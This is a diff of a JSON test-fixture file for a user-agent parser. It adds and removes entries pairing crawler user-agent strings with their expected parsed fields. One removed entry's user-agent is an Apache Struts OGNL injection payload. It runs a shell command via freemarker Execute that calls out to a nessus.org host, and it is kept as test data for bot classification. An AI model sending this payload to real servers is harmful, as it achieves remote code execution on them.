@@ -1,456 +1,6 @@
 [
   {
     "headers": {
-      "user-agent": "Mozilla/5.0 (compatible; PriEcoBot/1.0.0; +https://prieco.net)"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "Mozilla/5.0 (compatible; PriEcoBot/1.0.0; +https://prieco.net)"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "PriEcoBot",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "unknown",
-        "type": "search-bot",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "Mozilla/5.0 (compatible; cl0q-crawler/1.0; +https://cl0q.com/bot)"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "Mozilla/5.0 (compatible; cl0q-crawler/1.0; +https://cl0q.com/bot)"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "cl0q-crawler",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "cl0q",
-        "type": "search-bot",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "FindiseBot/1.0 (+https://findise.net/bot)"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "FindiseBot/1.0 (+https://findise.net/bot)"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "FindiseBot",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "unknown",
-        "type": "search-bot",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "Observer/1.0 (+https://obsrvr.net/about; crawler@obsrvr.net)"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "Observer/1.0 (+https://obsrvr.net/about; crawler@obsrvr.net)"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "Observer",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "unknown",
-        "type": "security-checker",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "RootEvidence/1.0"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "RootEvidence/1.0"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "RootEvidence",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "unknown",
-        "type": "security-checker",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "Mozilla/5.0 (compatible; crawlora-research/1.0; +https://crawlora.net/anti-bot-index)"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "Mozilla/5.0 (compatible; crawlora-research/1.0; +https://crawlora.net/anti-bot-index)"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "crawlora-research",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "unknown",
-        "type": "security-checker",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "InfoGuardDisclosureResearch/1.0 (https://www.infoguard.ch; +mailto:redteam@infoguard.ch) security.txt-discovery"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "InfoGuardDisclosureResearch/1.0 (https://www.infoguard.ch; +mailto:redteam@infoguard.ch) security.txt-discovery"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "InfoGuardDisclosureResearch",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "unknown",
-        "type": "security-checker",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "Mozilla/5.0 (compatible; wp2shell-check/1.0)"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "Mozilla/5.0 (compatible; wp2shell-check/1.0)"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "wp2shell-check",
-        "modus": null,
-        "version": "1.0.0",
-        "manufacturer": "unknown",
-        "type": "security-checker",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
-      "user-agent": "(#request.map=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) + (#request.map.setBean(#request.get('struts.valueStack')) == true).toString().substring(0,0) + (#request.map2=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) + (#request.map2.setBean(#request.get('map').get('context')) == true).toString().substring(0,0) + (#request.map3=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) + (#request.map3.setBean(#request.get('map2').get('memberAccess')) == true).toString().substring(0,0) + (#request.get('map3').put('excludedPackageNames',#@org.apache.commons.collections.BeanMap@{}.keySet()) == true).toString().substring(0,0) + (#request.get('map3').put('excludedClasses',#@org.apache.commons.collections.BeanMap@{}.keySet()) == true).toString().substring(0,0) + (#application.get('org.apache.tomcat.InstanceManager').newInstance('freemarker.template.utility.Execute').exec({'getent ahosts whuqnjfnugcvtg5so52xhj2kx24pwcpxawwmn2faak3nm6jxu2wa.was.nessus.org'}))"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "(#request.map=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) + (#request.map.setBean(#request.get('struts.valueStack')) == true).toString().substring(0,0) + (#request.map2=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) + (#request.map2.setBean(#request.get('map').get('context')) == true).toString().substring(0,0) + (#request.map3=#@org.apache.commons.collections.BeanMap@{}).toString().substring(0,0) + (#request.map3.setBean(#request.get('map2').get('memberAccess')) == true).toString().substring(0,0) + (#request.get('map3').put('excludedPackageNames',#@org.apache.commons.collections.BeanMap@{}.keySet()) == true).toString().substring(0,0) + (#request.get('map3').put('excludedClasses',#@org.apache.commons.collections.BeanMap@{}.keySet()) == true).toString().substring(0,0) + (#application.get('org.apache.tomcat.InstanceManager').newInstance('freemarker.template.utility.Execute').exec({'getent ahosts whuqnjfnugcvtg5so52xhj2kx24pwcpxawwmn2faak3nm6jxu2wa.was.nessus.org'}))"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "nmap",
-        "modus": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "type": "security-checker",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
       "user-agent": "DomainProbe/1.0"
     },
     "expected": {
@@ -3807,56 +3357,6 @@
   },
   {
     "headers": {
-      "user-agent": "${SECURITYTXT_UA:-securitytxt-research-crawler/1.0 (+RFC 9116 adoption measurement; contact: tobias.gattermayer@sit.fraunhofer.de)}"
-    },
-    "expected": {
-      "headers": {
-        "user-agent": "${SECURITYTXT_UA:-securitytxt-research-crawler/1.0 (+RFC 9116 adoption measurement; contact: tobias.gattermayer@sit.fraunhofer.de)}"
-      },
-      "device": {
-        "architecture": "",
-        "deviceName": null,
-        "marketingName": null,
-        "manufacturer": "unknown",
-        "brand": "unknown",
-        "display": {
-          "width": null,
-          "height": null,
-          "touch": false,
-          "size": null
-        },
-        "type": "unknown",
-        "ismobile": false,
-        "istv": false,
-        "dualOrientation": null,
-        "simCount": 0,
-        "bits": 0
-      },
-      "client": {
-        "name": "Generic Bot",
-        "modus": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "type": "crawler",
-        "isbot": true,
-        "bits": 0
-      },
-      "os": {
-        "name": null,
-        "marketingName": null,
-        "version": null,
-        "manufacturer": "unknown",
-        "bits": 0
-      },
-      "engine": {
-        "name": null,
-        "version": null,
-        "manufacturer": "unknown"
-      }
-    }
-  },
-  {
-    "headers": {
       "user-agent": "HSD-Public-Business-Contact-Research/1.0 (+website qualification; low-rate per domain)"
     },
     "expected": {
@@ -4989,6 +4489,506 @@
         "manufacturer": "unknown",
         "type": "unknown",
         "isbot": false,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "MolotowSiteCheck/1.0 (+https://molotow-web.com/site-check)"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "MolotowSiteCheck/1.0 (+https://molotow-web.com/site-check)"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "MolotowSiteCheck",
+        "modus": null,
+        "version": "1.0.0",
+        "manufacturer": "molotow-web-development",
+        "type": "crawler",
+        "isbot": true,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "Jetfuel-VLM-Raw-Fetch/1.0"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "Jetfuel-VLM-Raw-Fetch/1.0"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "Jetfuel-VLM-Raw-Fetch",
+        "modus": null,
+        "version": "1.0.0",
+        "manufacturer": "unknown",
+        "type": "crawler",
+        "isbot": true,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "gdat-laion-research/1.0"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "gdat-laion-research/1.0"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "gdat-laion-research",
+        "modus": null,
+        "version": "1.0.0",
+        "manufacturer": "unknown",
+        "type": "crawler",
+        "isbot": true,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "de-scanner/1.0 (+link discovery bot; kontakt: markusbra@gmail.com)"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "de-scanner/1.0 (+link discovery bot; kontakt: markusbra@gmail.com)"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "de-scanner",
+        "modus": null,
+        "version": "1.0.0",
+        "manufacturer": "unknown",
+        "type": "crawler",
+        "isbot": true,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "lead-scraper/0.1.0 (+mailto:leo.rink@me.com)"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "lead-scraper/0.1.0 (+mailto:leo.rink@me.com)"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "LeadScraper",
+        "modus": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "type": "crawler",
+        "isbot": true,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "n8n"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "n8n"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": null,
+        "modus": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "type": "unknown",
+        "isbot": false,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "msh-pdf-origin-canary/1"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "msh-pdf-origin-canary/1"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": null,
+        "modus": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "type": "unknown",
+        "isbot": false,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "HunterLogosRobot/1.0 (+https://logos.hunter.io/robot)"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "HunterLogosRobot/1.0 (+https://logos.hunter.io/robot)"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "HunterLogosRobot",
+        "modus": null,
+        "version": "1.0.0",
+        "manufacturer": "hunter-web-services",
+        "type": "crawler",
+        "isbot": true,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "JB-FDR-Research/1.0 (+kontakt: datenschutz@jb-finanzberatung.de)"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "JB-FDR-Research/1.0 (+kontakt: datenschutz@jb-finanzberatung.de)"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "JB-FDR-Research",
+        "modus": null,
+        "version": "1.0.0",
+        "manufacturer": "unknown",
+        "type": "crawler",
+        "isbot": true,
+        "bits": 0
+      },
+      "os": {
+        "name": null,
+        "marketingName": null,
+        "version": null,
+        "manufacturer": "unknown",
+        "bits": 0
+      },
+      "engine": {
+        "name": null,
+        "version": null,
+        "manufacturer": "unknown"
+      }
+    }
+  },
+  {
+    "headers": {
+      "user-agent": "VendiBot/1.0 (+https://vendigroup.eu/bot; kontakt: bot@vendigroup.eu)"
+    },
+    "expected": {
+      "headers": {
+        "user-agent": "VendiBot/1.0 (+https://vendigroup.eu/bot; kontakt: bot@vendigroup.eu)"
+      },
+      "device": {
+        "architecture": "",
+        "deviceName": null,
+        "marketingName": null,
+        "manufacturer": "unknown",
+        "brand": "unknown",
+        "display": {
+          "width": null,
+          "height": null,
+          "touch": false,
+          "size": null
+        },
+        "type": "unknown",
+        "ismobile": false,
+        "istv": false,
+        "dualOrientation": null,
+        "simCount": 0,
+        "bits": 0
+      },
+      "client": {
+        "name": "VendiBot",
+        "modus": null,
+        "version": "1.0.0",
+        "manufacturer": "vendi-group",
+        "type": "crawler",
+        "isbot": true,
         "bits": 0
       },
       "os": {
